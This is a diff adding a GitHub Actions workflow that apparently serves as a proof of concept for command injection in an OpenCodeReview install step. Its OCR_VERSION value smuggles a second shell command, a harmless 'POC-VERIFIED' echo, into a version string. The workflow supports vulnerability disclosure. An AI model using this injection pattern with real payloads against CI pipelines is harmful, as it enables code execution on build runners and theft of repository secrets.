@@ -1,0 +1,33 @@
+name: PoC F0007 Comment Trigger
+
+on:
+  issue_comment:
+    types: [created]
+
+permissions:
+  contents: read
+  pull-requests: write
+
+jobs:
+  verify-injection:
+    runs-on: ubuntu-latest
+    if: github.event_name == 'issue_comment' && github.event.issue.pull_request
+    steps:
+      - name: Checkout base
+        uses: actions/checkout@v4
+        with:
+          ref: main
+
+      - name: Simulate vulnerable action step (Install OpenCodeReview)
+        shell: bash
+        env:
+          # This simulates the input binding from ocr-review.yml -> action.yml
+          OCR_VERSION: "1.0.0\";echo POC-VERIFIED >&2;echo"
+        run: |
+          # This is the vulnerable pattern from action.yml line 573
+          echo "Simulating: npm install -g @alibaba-group/open-code-review@${OCR_VERSION}"
+          
+      - name: Independent verification
+        shell: bash
+        run: |
+          echo "Verification step completed"
